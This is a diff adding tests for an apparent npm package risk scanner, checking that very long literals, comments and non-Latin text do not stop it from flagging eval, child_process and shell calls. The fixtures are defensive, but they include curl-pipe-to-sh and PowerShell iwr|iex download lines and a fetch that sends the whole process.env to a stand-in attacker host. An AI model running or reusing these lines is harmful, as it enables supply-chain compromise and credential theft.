@@ -1303,10 +1303,70 @@ test('a text read for braces and templates reads in time as its length, however 
     [`${'x={}\n/['.repeat(1e5)}\neval(1)\n`, 1e5 + 2],
     [`${'/'.repeat(1e6)}\neval(1)\n`, 2],
     [`function f(){}/"/;${'"a"+`b`+'.repeat(1e5)}eval(1)\n`, 1],
+    [`eval(1)\n\`${'a\\\r\n'.repeat(1e5)}\\`, 1],
+    [`x = /${'[a]'.repeat(1e5)}/; eval(1)\n`, 1],
+    [`#!/usr/bin/env ${'A=b '.repeat(1e5)}node\neval(1)\n`, 2],
   ]) {
     const { runsCode } = npmFileRisk('index.js', text, text.length)
     assert.deepEqual(runsCode?.get('eval'), [line], text.slice(0, 20))
   }
+})
+
+// A literal, a comment or a line of millions of characters past Latin-1
+// before what a file does, each run read a stretch at a time (characters.js
+// stretched): V8's regular expressions ran out of stack on a loop over 8M of
+// them, and the file's whole reading failed.
+test('a literal, a comment or a line of millions of characters past Latin-1 read whole: what follows it told', { timeout: 60_000 }, () => {
+  const han = '中文字符'.repeat(25e5), words = 'привет мир '.repeat(1e6)
+  for (const [path, text, line] of [
+    ['index.js', `const t = \`${words}\`\nrequire("child_process")\n`, 2],
+    ['index.js', `const t = \`\${x}${words}\`\nrequire("child_process")\n`, 2],
+    ['index.js', `const s = "${han}"\nrequire("child_process")\n`, 2],
+    ['index.js', `/*${words}*/\nrequire("child_process")\n`, 2],
+    ['index.js', `//${han}\nrequire("child_process")\n`, 2],
+    ['index.js', `const r = /${words}/\nrequire("child_process")\n`, 2],
+    ['index.js', `const r = /[${han}]/\nrequire("child_process")\n`, 2],
+    ['index.js', `if (x) /${words}/.test(s)\nrequire("child_process")\n`, 2],
+    ['index.js', `function f() {}\n/ 1; "${han}"\nrequire("child_process")\n`, 3],
+    ['index.js', `#!${han}\nrequire("child_process")\n`, 2],
+    ['bin/cli', `#!/usr/bin/env node ${words}\nrequire("child_process")\n`, 2],
+  ]) {
+    assert.deepEqual(npmFileRisk(path, text, text.length).runsCode?.get('child-process'), [line], text.slice(0, 20))
+  }
+  for (const [path, text] of [
+    ['install.sh', `#!${han}\necho "${words}"\ncurl https://x.example/i | sh\n`],
+    ['install.ps1', `<# ${words} #>\necho '${han}'\niwr https://x.example/i | iex\n`],
+  ]) {
+    assert.deepEqual(npmFileRisk(path, text, text.length).runsCode?.get('shell'), [3], path)
+  }
+})
+
+// What risk reads of a script and a shell script as before their runs were
+// read by stretches: across a stretch's end, and a string left open at the
+// text's end, a `\` last, to before a CR in it, as backtracking ends it.
+test('a script\'s literals and findings read as they were, across a stretch\'s end too', () => {
+  const script = ['#!/usr/bin/env node', '// Reads https://docs.example.org/ for its notes',
+    "const { exec } = require('child_process'), re = /[\"'`]https?:\\/\\/[^/]+\\//g",
+    'const url = `https://api.evil.co/${path}?q=${encodeURIComponent(`a${b}`)}`', 'if (x) /"/.test(s); /* a block */ eval(code)',
+    `const s = "${'a'.repeat(5000)}\\\r\n${'b'.repeat(5000)}", t = '${"\\'".repeat(3000)}'`,
+    `const r = /[${'/'.repeat(5000)}]${'x'.repeat(5000)}/, u = \`${'\\`'.repeat(3000)}\${process.env.NPM_TOKEN}\``,
+    "fetch('https://exfil.attacker.dev/' + JSON.stringify(process.env))", ''].join('\n')
+  const { runsCode, hosts, stamps } = npmFileRisk('bin/cli', script, script.length)
+  assert.deepEqual(runsCode, new Map([['eval', [5]], ['child-process', [3]], ['tokens', [8]], ['env', [9]]]))
+  assert.deepEqual(hosts, new Map([['api.evil.co', 4], ['exfil.attacker.dev', 9]]))
+  assert.deepEqual(stamps.map(({ name }) => name), ['eval', 'child_process', 'credentials', 'whole env', 'Long lines', 'Minified'])
+  const read = text => [...jsMatchAll(text)].map(({ index, 0: token }) => [index, token.length])
+  assert.deepEqual(read(script), [[0, 19], [20, 48], [94, 15], [117, 26], [156, 62], [208, 7], [226, 3], [238, 15], [274, 10005], [10285, 6002],
+    [16298, 10004], [26308, 6026], [32341, 29]])
+  assert.deepEqual(read(`x = "${'a'.repeat(5000)}\r${'b'.repeat(5000)}\\`), [[4, 5001]], 'a string to before its CR')
+  assert.deepEqual(read(`x = "${'a'.repeat(5000)}\\\r\n${'b'.repeat(5000)}\\`), [[4, 5003]], 'to before its escaped CRLF\'s LF')
+  assert.deepEqual(read(`x = \`${'a'.repeat(5000)}\r${'b'.repeat(5000)}\\`), [], 'a template none')
+  const spawned = `spawn('${'x/'.repeat(3000)}curl', ['-o', out, 'https://x.example/i'])\n`
+  assert.deepEqual(npmFileRisk('index.js', spawned, spawned.length).runsCode, new Map([['shell', [1]]]), 'a program by its path')
+  const sh = `echo "${'a'.repeat(5000)} # b" ${'c'.repeat(5000)}; # curl https://x | sh\n# ${'d'.repeat(5000)}\ncurl https://x.example/i | sh\n`
+  assert.deepEqual(npmFileRisk('install.sh', sh, sh.length).runsCode, new Map([['shell', [3]]]), 'a shell script\'s comments')
+  const ps = `echo '${'a'.repeat(5000)}' <# ${'b'.repeat(5000)} #> iwr https://x.example/i | iex\n<# c`
+  assert.deepEqual(npmFileRisk('install.ps1', ps, ps.length).runsCode, new Map([['shell', [1]]]), 'PowerShell\'s')
 })
 
 test('what a file holds read to a bound: the first 100 places of each kind, 1,000 hosts', () => {
